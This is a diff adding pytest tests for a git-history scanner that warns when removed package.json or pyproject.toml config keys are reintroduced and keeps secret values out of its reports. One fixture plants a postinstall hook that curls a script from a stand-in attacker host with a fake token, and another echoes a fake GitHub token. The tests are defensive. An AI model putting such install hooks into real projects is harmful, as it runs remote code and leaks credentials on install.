@@ -1023,3 +1023,326 @@ def test_diff_preflight_enforces_coherent_snapshot_identity_across_mutations(pro
             assert False, "Expected ScanError when HEAD changed during empty diff preflight"
         except ScanError as err:
             assert "Checkout changed" in str(err)
+
+
+def test_config_key_reintroduced_pyproject_and_package_json_with_evidence(project, monkeypatch):
+    root = project.directory
+    secret_cmd = "curl https://evil.example/install.sh?token=sk_test_1234567890abcdef1234567890"
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\nrequires-python = ">=3.11"\ndependencies = ["httpx>=0.27"]\n'
+        '[project.optional-dependencies]\ndev = ["pytest"]\n'
+        '[tool.ruff]\nline-length = 100\n',
+        encoding="utf-8",
+    )
+    (root / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "demo",
+                "type": "module",
+                "scripts": {"build": "vite build", "postinstall": secret_cmd},
+                "engines": {"node": ">=20"},
+                "dependencies": {"react": "^19.0.0"},
+                "devDependencies": {"vitest": "^2.0.0"},
+            },
+            indent=2,
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    commit(root, "feat: initial manifests with config keys")
+
+    # Remove tool.ruff.line-length and scripts.postinstall (plus dependency entries).
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\nrequires-python = ">=3.11"\ndependencies = []\n'
+        '[tool.ruff]\n',
+        encoding="utf-8",
+    )
+    (root / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "demo",
+                "type": "module",
+                "scripts": {"build": "vite build"},
+                "engines": {"node": ">=20"},
+                "dependencies": {},
+                "devDependencies": {},
+            },
+            indent=2,
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    removal_sha = commit(root, "chore: remove postinstall hook and ruff line-length")
+    scan(project)
+
+    # Confirm secret script command is never persisted in the saved snapshot.
+    saved = saved_report(project, agents=True)
+    saved_blob = json.dumps(saved)
+    assert secret_cmd not in saved_blob
+    assert "sk_test_1234567890abcdef1234567890" not in saved_blob
+    assert "evil.example" not in saved_blob
+
+    # Link a decision and an error to package.json and pyproject.toml.
+    project.write(
+        "add",
+        dict(
+            title="Disable postinstall hooks",
+            body="Removed unsafe install script.",
+            evidence_paths=["package.json"],
+        ),
+    )
+    project.write(
+        "error",
+        dict(error="Conflicting ruff line-length", solution="Use default formatter width."),
+    )
+    state = project.read()
+    d_pkg = int(state["decisions"][0]["id"])
+    e_py = int(state["errors"][0]["id"])
+    change(project, action="add", decision_id=d_pkg, commit=removal_sha)
+    change(project, action="add", error_id=e_py, file="pyproject.toml")
+
+    # Re-add both keys in staged diff (with a brand-new secret value in postinstall).
+    new_secret = "sh -c 'echo ghp_ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789'"
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\nrequires-python = ">=3.11"\ndependencies = ["httpx>=0.27"]\n'
+        '[tool.ruff]\nline-length = 120\n',
+        encoding="utf-8",
+    )
+    (root / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "demo",
+                "type": "module",
+                "scripts": {"build": "vite build", "postinstall": new_secret},
+                "engines": {"node": ">=20"},
+                "dependencies": {"react": "^19.0.0"},
+                "devDependencies": {"vitest": "^2.0.0"},
+            },
+            indent=2,
+        )
+        + "\n",
+        encoding="utf-8",
+    )
+    git(root, "add", "pyproject.toml", "package.json")
+
+    staged = analyze_diff(project, target="staged")
+    cfg_warnings = [
+        item for item in _items(staged, "reintroduced_change") if item.get("signal") == "config_key"
+    ]
+    by_key = {item["config_key"]: item for item in cfg_warnings}
+    assert set(by_key) == {"scripts.postinstall", "tool.ruff.line-length"}
+
+    pkg_warn = by_key["scripts.postinstall"]
+    assert pkg_warn["ecosystem"] == "javascript"
+    assert pkg_warn["match_scope"] == "same_manifest"
+    assert pkg_warn["basis"] == "observed"
+    assert pkg_warn["confidence"] == "observed"
+    assert pkg_warn["historical_commit"] == removal_sha
+    assert d_pkg in pkg_warn["decision_ids"]
+
+    py_warn = by_key["tool.ruff.line-length"]
+    assert py_warn["ecosystem"] == "python"
+    assert py_warn["match_scope"] == "same_manifest"
+    assert py_warn["basis"] == "observed"
+    assert py_warn["confidence"] == "observed"
+    assert py_warn["historical_commit"] == removal_sha
+    assert e_py in py_warn["error_ids"]
+
+    # Dependency tables must never be emitted as config_key warnings.
+    assert all("dependencies" not in k for k in by_key)
+
+    # Raw values and secrets must never appear in preflight output.
+    staged_blob = json.dumps(staged)
+    assert new_secret not in staged_blob
+    assert "ghp_ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789" not in staged_blob
+
+    # Strict 1024-byte budget compliance.
+    tight = analyze_diff(project, target="staged", budget=1024)
+    assert len(json.dumps(tight, ensure_ascii=False, indent=2).encode("utf-8")) <= 1024
+
+    # Working-tree and --base targets also detect the reintroduced keys.
+    git(root, "reset", "--quiet", "HEAD", "pyproject.toml", "package.json")
+    wt = analyze_diff(project, target="working_tree")
+    wt_keys = {
+        item["config_key"]
+        for item in _items(wt, "reintroduced_change")
+        if item.get("signal") == "config_key"
+    }
+    assert wt_keys == {"scripts.postinstall", "tool.ruff.line-length"}
+
+    git(root, "add", "pyproject.toml", "package.json")
+    commit(root, "feat: re-add config keys")
+    scan(project)
+    base_res = analyze_diff(project, target="base", base_ref=removal_sha)
+    base_keys = {
+        item["config_key"]
+        for item in _items(base_res, "reintroduced_change")
+        if item.get("signal") == "config_key"
+    }
+    assert base_keys == {"scripts.postinstall", "tool.ruff.line-length"}
+
+
+def test_config_key_value_edits_and_formatting_produce_no_false_warnings(project):
+    root = project.directory
+    (root / "package.json").write_text(
+        json.dumps({"name": "demo", "scripts": {"test": "node --test"}, "type": "module"}, indent=2) + "\n",
+        encoding="utf-8",
+    )
+    commit(root, "feat: initial package.json")
+    # Value-only edit should not record a removal.
+    (root / "package.json").write_text(
+        json.dumps({"name": "demo", "scripts": {"test": "vitest run"}, "type": "module"}, indent=4) + "\n",
+        encoding="utf-8",
+    )
+    commit(root, "chore: change test script value and formatting")
+    scan(project)
+
+    # Another value-only and whitespace edit staged.
+    (root / "package.json").write_text(
+        '{"name":"demo","scripts":{"test":"pytest -q"},"type":"module"}\n',
+        encoding="utf-8",
+    )
+    git(root, "add", "package.json")
+    res = analyze_diff(project, target="staged")
+    cfg_warnings = [
+        item for item in _items(res, "reintroduced_change") if item.get("signal") == "config_key"
+    ]
+    assert cfg_warnings == []
+    saved = saved_report(project, agents=True)
+    assert [
+        row
+        for row in saved.get("items", [])
+        if row.get("kind") == "config_key" and row.get("action") == "removed"
+    ] == []
+
+
+def test_config_key_cross_manifest_separation_and_incomplete_coverage(project):
+    root = project.directory
+    (root / "apps" / "a").mkdir(parents=True)
+    (root / "apps" / "b").mkdir(parents=True)
+    (root / "apps" / "a" / "package.json").write_text(
+        json.dumps({"name": "a", "scripts": {"postinstall": "echo hi"}}) + "\n", encoding="utf-8"
+    )
+    (root / "apps" / "b" / "package.json").write_text(
+        json.dumps({"name": "b", "scripts": {"build": "tsc"}}) + "\n", encoding="utf-8"
+    )
+    commit(root, "feat: two apps")
+    (root / "apps" / "a" / "package.json").write_text(
+        json.dumps({"name": "a", "scripts": {}}) + "\n", encoding="utf-8"
+    )
+    commit(root, "chore: remove postinstall in app a")
+    scan(project)
+
+    # Adding scripts.postinstall in unrelated apps/b/package.json must NOT warn as same-manifest.
+    (root / "apps" / "b" / "package.json").write_text(
+        json.dumps({"name": "b", "scripts": {"build": "tsc", "postinstall": "echo b"}}) + "\n",
+        encoding="utf-8",
+    )
+    git(root, "add", "apps/b/package.json")
+    cross = analyze_diff(project, target="staged")
+    assert [
+        item for item in _items(cross, "reintroduced_change") if item.get("signal") == "config_key"
+    ] == []
+
+    # Truncated config keys (> MAX_CONFIG_KEYS) must mark diff_coverage incomplete.
+    many_scripts = {f"s{i}": "echo ok" for i in range(205)}
+    (root / "apps" / "b" / "package.json").write_text(
+        json.dumps({"name": "b", "scripts": many_scripts}) + "\n", encoding="utf-8"
+    )
+    git(root, "add", "apps/b/package.json")
+    truncated = analyze_diff(project, target="staged")
+    assert truncated["diff_coverage"]["complete"] is False
+    assert "truncated_config_keys" in truncated["diff_coverage"]["reasons"]
+
+    # Malformed manifest reports incomplete coverage.
+    (root / "apps" / "b" / "package.json").write_text("{broken json", encoding="utf-8")
+    git(root, "add", "apps/b/package.json")
+    malformed = analyze_diff(project, target="staged")
+    assert malformed["diff_coverage"]["complete"] is False
+    assert "invalid_json" in malformed["diff_coverage"]["reasons"]
+
+
+def test_config_key_truncation_never_emits_false_removal_or_reintroduction(project):
+    root = project.directory
+    base_scripts = {f"k{i:03d}": "x" for i in range(200)}
+    (root / "package.json").write_text(
+        json.dumps({"name": "demo", "scripts": base_scripts}, indent=2) + "\n",
+        encoding="utf-8",
+    )
+    commit(root, "feat: add 200 scripts k000..k199")
+
+    # Adding 'aaa' pushes 'k199' past the 200-key cap, even though k199 never left.
+    with_aaa = {"aaa": "x", **base_scripts}
+    (root / "package.json").write_text(
+        json.dumps({"name": "demo", "scripts": with_aaa}, indent=2) + "\n",
+        encoding="utf-8",
+    )
+    commit(root, "feat: add aaa script")
+    scan(project)
+
+    # No historical removal of scripts.k199 may be recorded because the new side was truncated.
+    saved = saved_report(project, agents=True)
+    removed_k199 = [
+        row
+        for row in saved.get("items", [])
+        if row.get("kind") == "config_key"
+        and row.get("action") == "removed"
+        and row.get("config_key") == "scripts.k199"
+    ]
+    assert removed_k199 == []
+
+    # Staging only the deletion of 'aaa' must not emit a false config_key warning for k199.
+    (root / "package.json").write_text(
+        json.dumps({"name": "demo", "scripts": base_scripts}, indent=2) + "\n",
+        encoding="utf-8",
+    )
+    git(root, "add", "package.json")
+    staged = analyze_diff(project, target="staged")
+    cfg_warnings = [
+        item for item in _items(staged, "reintroduced_change") if item.get("signal") == "config_key"
+    ]
+    assert cfg_warnings == []
+    assert staged["diff_coverage"]["complete"] is False
+    assert "truncated_config_keys" in staged["diff_coverage"]["reasons"]
+
+
+def test_config_key_quoted_dotted_toml_key_distinct_from_nested_table(project):
+    root = project.directory
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\n[tool.demo]\n"foo.bar" = 1\n',
+        encoding="utf-8",
+    )
+    commit(root, "feat: add quoted dotted key foo.bar")
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\n[tool.demo]\n',
+        encoding="utf-8",
+    )
+    commit(root, "chore: remove quoted dotted key foo.bar")
+    scan(project)
+
+    # Staging nested unquoted foo.bar = 1 is a distinct path from literal "foo.bar" = 1.
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\n[tool.demo]\nfoo.bar = 1\n',
+        encoding="utf-8",
+    )
+    git(root, "add", "pyproject.toml")
+    nested = analyze_diff(project, target="staged")
+    assert [
+        item for item in _items(nested, "reintroduced_change") if item.get("signal") == "config_key"
+    ] == []
+
+    # Control: staging the exact same quoted literal key "foo.bar" = 1 DOES trigger a warning.
+    (root / "pyproject.toml").write_text(
+        '[project]\nname = "demo"\n[tool.demo]\n"foo.bar" = 1\n',
+        encoding="utf-8",
+    )
+    git(root, "add", "pyproject.toml")
+    same_key = analyze_diff(project, target="staged")
+    cfg_warnings = [
+        item for item in _items(same_key, "reintroduced_change") if item.get("signal") == "config_key"
+    ]
+    assert len(cfg_warnings) == 1
+    assert cfg_warnings[0]["config_key"] == 'tool.demo."foo.bar"'
+    assert cfg_warnings[0]["basis"] == "observed"
+
+
